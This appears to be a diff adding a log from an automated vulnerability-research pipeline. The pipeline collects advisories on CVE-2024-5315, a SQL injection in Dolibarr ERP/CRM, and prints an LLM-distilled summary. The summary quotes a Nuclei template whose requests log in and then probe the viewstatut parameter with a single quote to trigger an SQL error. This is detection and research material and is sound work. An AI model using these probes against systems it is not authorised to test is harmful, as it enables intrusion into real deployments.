@@ -1,0 +1,63 @@
+2026-08-09 15:08:37,615 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-q8x7-jc3h-p8xc
+2026-08-09 15:08:37,615 - INFO     - Advisory ID: GHSA-q8x7-jc3h-p8xc
+2026-08-09 15:08:37,616 - INFO     - Fetching via web scraping...
+2026-08-09 15:08:38,884 - INFO     - Found CVE ID(s): CVE-2024-5315
+2026-08-09 15:08:38,887 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 15:08:39,667 - INFO     - Fetching content from URL using undetected-chromedriver: https://www.incibe.es/en/incibe-cert/notices/aviso/multiple-vulnerabilities-dolibarrs-erp-cms...
+2026-08-09 15:09:01,757 - INFO     - Found CVE ID(s): CVE-2024-5314, CVE-2024-5315
+2026-08-09 15:09:04,364 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/07249ab6d8ecbc36a06d8640d3eff324decb579e/http/cves/2024/CVE-2024-5315.yaml...
+2026-08-09 15:09:18,609 - INFO     - Found CVE ID(s): CVE-2024-5315
+2026-08-09 15:09:18,827 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 15:09:21,942 - INFO     - Distilled thought-template:
+### Vulnerability Class: SQL Injection in Dolibarr ERP/CRM 9.0.1 (CVE-2024-5315, CWE-89)
+
+**Core Principle / Root Cause**: The root cause of the vulnerability is the improper neutralization of user-supplied input within database queries. Specifically, input passed via the `viewstatut` parameter in `list.php` is directly concatenated or insufficiently sanitized before being processed by the SQL query backend, allowing attackers to manipulate the query structure.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The vulnerable functionality resides within the application's order management module, specifically at `/dolibarr/commande/list.php` (or `/htdocs/commande/list.php` depending on the deployment structure).
+- **Parameter Manipulation**: The `viewstatut` GET parameter is targeted for injection. By injecting characters such as a single quote (`'`), the attacker disrupts the expected SQL syntax.
+- **Error-Based Feedback**: The application responds with database error messages (e.g., "You have an error in your SQL syntax"), confirming that the input is being interpreted as part of the SQL command and revealing the injection vector.
+
+**Detection / Verification Strategy**:
+1. **Authentication Phase**: Obtain a valid session by authenticating against the application via a POST request to the login endpoint (`/htdocs/index.php?mainmenu=home`), providing valid credentials and capturing the session cookie (`DOLSESSID_`).
+2. **Injection Probe**: Issue an HTTP GET request to the vulnerable endpoint (`/htdocs/commande/list.php`) with a payload appended to the `viewstatut` parameter (e.g., `viewstatut=x%27`).
+3. **Response Validation**: Inspect the HTTP response body for database syntax error messages indicating that the SQL query was broken or improperly handled, which confirms the presence of the SQL injection vulnerability.
+
+**Concrete Example Analysis**:
+The provided source text is a Nuclei template that automates the verification of CVE-2024-5315. Below is the critical raw HTTP request block showing the authentication and exploitation sequence:
+
+```yaml
+http:
+  - raw:
+      - |
+        POST /htdocs/index.php?mainmenu=home HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        loginfunction=loginfunction&username={{username}}&password={{password}}
+
+      - |
+        GET /htdocs/commande/list.php?viewstatut=x%27 HTTP/1.1
+        Host: {{Hostname}}
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: body_2
+        words:
+          - You have an error in your SQL syntax
+
+      - type: word
+        part: header_1
+        words:
+          - 'Set-Cookie: DOLSESSID_'
+
+      - type: word
+        part: body_1
+        words:
+          - SuperAdmin
+```
+
+- **Step 1 (Authentication)**: The first request performs a login using form-urlencoded data (`loginfunction`, `username`, `password`) to establish a valid session, verified by checking the `Set-Cookie: DOLSESSID_` header and the presence of application indicators like `SuperAdmin` in the response body.
+- **Step 2 (Exploitation/Detection)**: The second request leverages the authenticated session to target the `list.php` script, appending the malicious payload `x%27` (representing `x'`) to the `viewstatut` parameter.
+- **Step 3 (Matching)**: The matcher verifies vulnerability presence by checking if the resulting response (`body_2`) contains the explicit SQL syntax error message (`You have an error in your SQL syntax`).
